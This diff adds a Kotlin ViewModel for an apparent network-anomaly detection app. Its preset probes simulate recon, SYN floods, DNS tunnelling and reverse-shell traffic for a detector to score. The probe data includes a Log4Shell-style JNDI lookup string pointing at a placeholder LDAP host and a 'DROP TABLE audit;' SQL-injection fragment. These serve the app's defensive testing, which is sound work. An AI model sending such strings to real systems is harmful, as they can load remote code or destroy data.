@@ -1,0 +1,302 @@
+package com.saki.telemetry.ui
+
+import android.content.Context
+import androidx.lifecycle.ViewModel
+import androidx.lifecycle.ViewModelProvider
+import androidx.lifecycle.viewModelScope
+import com.saki.telemetry.AppContainer
+import com.saki.telemetry.core.SqlGuardStats
+import com.saki.telemetry.core.VaultSnapshot
+import com.saki.telemetry.data.GovernanceControlEntity
+import com.saki.telemetry.data.SimulationRunEntity
+import com.saki.telemetry.engine.AuditProgressState
+import com.saki.telemetry.engine.AuditWorkloadSize
+import com.saki.telemetry.engine.FlowTelemetryPayload
+import com.saki.telemetry.engine.GovernanceCadenceItem
+import com.saki.telemetry.engine.RustAnomalyVerdict
+import com.saki.telemetry.engine.ThreatTier
+import com.saki.telemetry.reporting.ReportWatermarker
+import kotlinx.coroutines.flow.MutableStateFlow
+import kotlinx.coroutines.flow.SharingStarted
+import kotlinx.coroutines.flow.StateFlow
+import kotlinx.coroutines.flow.asStateFlow
+import kotlinx.coroutines.flow.combine
+import kotlinx.coroutines.flow.stateIn
+import kotlinx.coroutines.launch
+import java.util.concurrent.atomic.AtomicInteger
+import kotlin.random.Random
+
+enum class ProbePreset(val label: String, val badge: String) {
+    NORMAL_HTTPS("Normal HTTPS", "BASE"),
+    NMAP_RECON("Nmap Sweep", "ELEV"),
+    HIKARI_PORT("Hikari 4444", "ELEV"),
+    DNS_TUNNEL("DNS Tunnel", "ELEV"),
+    SYN_FLOOD("SYN Flood", "CRIT"),
+    DESER_GADGET("JNDI Gadget", "CRIT"),
+    WIFI_TOF("Wi-Fi TOF", "CRIT"),
+    EMF_GLITCH("EMF NaN SHTF", "SHTF")
+}
+
+enum class JournalFilter(val label: String) {
+    ALL("All"),
+    CRITICAL_PLUS("Critical+"),
+    SHTF_ONLY("SHTF"),
+    HIKARI_BLOCKED("Hikari Blocked")
+}
+
+class SakiViewModel(
+    private val container: AppContainer
+) : ViewModel() {
+
+    private val probeCounter = AtomicInteger(100)
+
+    val liveAnomalyFeed: StateFlow<List<RustAnomalyVerdict>> = container.orchestrator.liveAnomalyFeed
+    val vaultState: StateFlow<VaultSnapshot> = container.orchestrator.vaultState
+    val sqlGuardStats: StateFlow<SqlGuardStats> = container.orchestrator.sqlGuardStats
+    val auditProgress: StateFlow<AuditProgressState> = container.batchSimulationController.progress
+
+    val persistedVerdicts: StateFlow<List<RustAnomalyVerdict>> = container.repository.persistedVerdicts
+        .stateIn(viewModelScope, SharingStarted.WhileSubscribed(5_000), emptyList())
+
+    val simulationRuns: StateFlow<List<SimulationRunEntity>> = container.repository.simulationRuns
+        .stateIn(viewModelScope, SharingStarted.WhileSubscribed(5_000), emptyList())
+
+    val governanceControls: StateFlow<List<GovernanceControlEntity>> =
+        container.repository.governanceControls
+            .stateIn(viewModelScope, SharingStarted.WhileSubscribed(5_000), emptyList())
+
+    private val _watermarkEnabled = MutableStateFlow(true)
+    val watermarkEnabled: StateFlow<Boolean> = _watermarkEnabled.asStateFlow()
+
+    private val _journalFilter = MutableStateFlow(JournalFilter.ALL)
+    val journalFilter: StateFlow<JournalFilter> = _journalFilter.asStateFlow()
+
+    val filteredJournalVerdicts: StateFlow<List<RustAnomalyVerdict>> =
+        combine(persistedVerdicts, _journalFilter) { list, filter ->
+            when (filter) {
+                JournalFilter.ALL -> list
+                JournalFilter.CRITICAL_PLUS -> list.filter {
+                    it.threatTier == ThreatTier.CRITICAL || it.threatTier == ThreatTier.SHTF_REDLINED
+                }
+                JournalFilter.SHTF_ONLY -> list.filter { it.shtfRedlined }
+                JournalFilter.HIKARI_BLOCKED -> list.filter { it.hikariPortBlocked }
+            }
+        }.stateIn(viewModelScope, SharingStarted.WhileSubscribed(5_000), emptyList())
+
+    private val _selectedVerdict = MutableStateFlow<RustAnomalyVerdict?>(null)
+    val selectedVerdict: StateFlow<RustAnomalyVerdict?> = _selectedVerdict.asStateFlow()
+
+    val governanceCadence: List<GovernanceCadenceItem> = listOf(
+        GovernanceCadenceItem(
+            cadence = "QUARTERLY",
+            title = "RACI Ownership & Hikari Blocklist Audit",
+            detail = "Revalidate AI governance RACI role assignments and review Hikari TCP/UDP restricted port rules against active network models.",
+            frameworkRef = "PurpleSec §6.3 • Every 3 Months"
+        ),
+        GovernanceCadenceItem(
+            cadence = "BIANNUAL",
+            title = "DPIA & MITRE ATT&CK Mobile Thresholds",
+            detail = "Update Data Privacy Impact Assessments for local telemetry vault caching and recalibrate adversarial robustness scoring.",
+            frameworkRef = "GDPR Art.35 • Every 6 Months"
+        ),
+        GovernanceCadenceItem(
+            cadence = "ANNUAL",
+            title = "Full Compliance Audit & Origin Seal Re-Sign",
+            detail = "Comprehensive audit against NIST AI RMF, EU AI Act risk tiers, and ISO 42001 with cryptographic re-signing of SakProvenance seal.",
+            frameworkRef = "NIST AI RMF / ISO 42001 • Every 12 Months"
+        )
+    )
+
+    init {
+        viewModelScope.launch {
+            container.repository.ensureDefaultGovernanceControls()
+        }
+    }
+
+    fun toggleWatermark() {
+        _watermarkEnabled.value = !_watermarkEnabled.value
+    }
+
+    fun selectVerdict(verdict: RustAnomalyVerdict?) {
+        _selectedVerdict.value = verdict
+    }
+
+    fun setJournalFilter(filter: JournalFilter) {
+        _journalFilter.value = filter
+    }
+
+    fun injectPresetProbe(preset: ProbePreset) {
+        val seq = probeCounter.incrementAndGet()
+        val payload = when (preset) {
+            ProbePreset.NORMAL_HTTPS -> FlowTelemetryPayload(
+                flowId = "LIVE-HTTPS-$seq",
+                sourceIp = "10.0.4.18",
+                destinationIp = "10.0.1.44",
+                destinationPort = 443,
+                protocol = "TCP",
+                payloadBytes = "GET /v1/telemetry/ping HTTP/2\r\nHost: saki.local\r\n".toByteArray(),
+                synPacketsPerSec = 4,
+                distinctPortsTouched = 1
+            )
+            ProbePreset.NMAP_RECON -> FlowTelemetryPayload(
+                flowId = "LIVE-RECON-$seq",
+                sourceIp = "192.168.44.71",
+                destinationIp = "10.0.2.10",
+                destinationPort = 8080,
+                protocol = "TCP",
+                payloadBytes = "NMAP_SYN_SWEEP_PROFILES_28_PORTS".toByteArray(),
+                synPacketsPerSec = 62,
+                distinctPortsTouched = 28
+            )
+            ProbePreset.HIKARI_PORT -> FlowTelemetryPayload(
+                flowId = "LIVE-HIKARI-$seq",
+                sourceIp = "192.168.44.92",
+                destinationIp = "10.0.9.14",
+                destinationPort = 4444,
+                protocol = "TCP",
+                payloadBytes = "HIKARI_BLOCK_TEST_REVERSE_SHELL_HANDSHAKE".toByteArray(),
+                synPacketsPerSec = 22,
+                distinctPortsTouched = 4
+            )
+            ProbePreset.DNS_TUNNEL -> {
+                val randomTunnel = ByteArray(128) { Random.nextInt(33, 126).toByte() }
+                FlowTelemetryPayload(
+                    flowId = "LIVE-DNSTUN-$seq",
+                    sourceIp = "10.0.4.89",
+                    destinationIp = "1.1.1.1",
+                    destinationPort = 53,
+                    protocol = "UDP",
+                    payloadBytes = randomTunnel,
+                    synPacketsPerSec = 14,
+                    distinctPortsTouched = 1
+                )
+            }
+            ProbePreset.SYN_FLOOD -> FlowTelemetryPayload(
+                flowId = "LIVE-SYNFLD-$seq",
+                sourceIp = "172.16.99.201",
+                destinationIp = "10.0.1.10",
+                destinationPort = 443,
+                protocol = "TCP",
+                payloadBytes = "SYN_FLOOD_BURST_VECTOR_1820PPS".toByteArray(),
+                synPacketsPerSec = 1_820,
+                distinctPortsTouched = 1
+            )
+            ProbePreset.DESER_GADGET -> FlowTelemetryPayload(
+                flowId = "LIVE-GADGET-$seq",
+                sourceIp = "172.16.99.104",
+                destinationIp = "10.0.1.25",
+                destinationPort = 8443,
+                protocol = "TCP",
+                payloadBytes = "POST /rpc HTTP/1.1\r\nX-Origin: 198.51.100.42\r\n\r\nrO0ABXNyAC9qYXZh \${jndi:ldap://198.51.100.42:1389/Exploit}".toByteArray(),
+                synPacketsPerSec = 18,
+                distinctPortsTouched = 2
+            )
+            ProbePreset.WIFI_TOF -> FlowTelemetryPayload(
+                flowId = "LIVE-WIFITOF-$seq",
+                sourceIp = "10.0.8.55",
+                destinationIp = "10.0.1.1",
+                destinationPort = 443,
+                protocol = "UDP",
+                payloadBytes = "IEEE80211_FTM_LONG_RANGE_TOF_FRAME".toByteArray(),
+                wifiTofMeters = 196.4f
+            )
+            ProbePreset.EMF_GLITCH -> FlowTelemetryPayload(
+                flowId = "LIVE-SHTF-$seq",
+                sourceIp = "169.254.0.1",
+                destinationIp = "127.0.0.1",
+                destinationPort = 8081,
+                protocol = "TCP",
+                payloadBytes = "HARDWARE_EMF_GLITCH_NAN_INJECTION; DROP TABLE audit;".toByteArray(),
+                emfSensorReading = Float.NaN
+            )
+        }
+
+        viewModelScope.launch {
+            container.orchestrator.evaluateAndOrchestrate(payload, persistToVault = true)
+        }
+    }
+
+    fun injectCustomFlow(
+        sourceIp: String,
+        destinationIp: String,
+        destinationPort: Int,
+        protocol: String,
+        payloadText: String,
+        synRate: Int,
+        distinctPorts: Int,
+        wifiTofMeters: Float,
+        injectEmfNan: Boolean
+    ) {
+        val seq = probeCounter.incrementAndGet()
+        val payload = FlowTelemetryPayload(
+            flowId = "CUSTOM-$seq",
+            sourceIp = sourceIp.ifBlank { "10.0.4.20" },
+            destinationIp = destinationIp.ifBlank { "10.0.1.10" },
+            destinationPort = destinationPort.coerceIn(1, 65535),
+            protocol = protocol.ifBlank { "TCP" },
+            payloadBytes = payloadText.toByteArray(Charsets.UTF_8),
+            synPacketsPerSec = synRate.coerceAtLeast(0),
+            distinctPortsTouched = distinctPorts.coerceAtLeast(1),
+            wifiTofMeters = wifiTofMeters.coerceAtLeast(0f),
+            emfSensorReading = if (injectEmfNan) Float.NaN else 0.41f
+        )
+        viewModelScope.launch {
+            container.orchestrator.evaluateAndOrchestrate(payload, persistToVault = true)
+        }
+    }
+
+    fun selectAuditWorkload(size: AuditWorkloadSize) {
+        container.batchSimulationController.selectWorkload(size)
+    }
+
+    fun runSelfAudit(context: Context) {
+        container.batchSimulationController.startSelfAuditCycle(
+            scope = viewModelScope,
+            context = context
+        )
+    }
+
+    fun abortSelfAudit() {
+        container.batchSimulationController.abortCycle()
+    }
+
+    fun rotateVaultKeys() {
+        container.orchestrator.rotateVaultKeysManually()
+    }
+
+    fun restoreNominalSession() {
+        container.orchestrator.restoreNominalAfterLockdown()
+    }
+
+    fun clearLiveFeed() {
+        container.orchestrator.clearLiveFeed()
+    }
+
+    fun clearPersistedJournal() {
+        viewModelScope.launch {
+            container.repository.clearPersistedVerdicts()
+        }
+    }
+
+    fun toggleGovernanceControl(controlId: String, currentVerified: Boolean) {
+        viewModelScope.launch {
+            container.repository.toggleGovernanceControl(controlId, !currentVerified)
+        }
+    }
+
+    fun exportWatermarkedReport(context: Context) {
+        val report = ReportWatermarker.buildSignedEvidenceReport(
+            vault = vaultState.value,
+            verdicts = persistedVerdicts.value.ifEmpty { liveAnomalyFeed.value },
+            controls = governanceControls.value
+        )
+        ReportWatermarker.shareEvidenceReport(context, report)
+    }
+
+    class Factory(private val container: AppContainer) : ViewModelProvider.Factory {
+        @Suppress("UNCHECKED_CAST")
+        override fun <T : ViewModel> create(modelClass: Class<T>): T {
+            return SakiViewModel(container) as T
+        }
+    }
+}
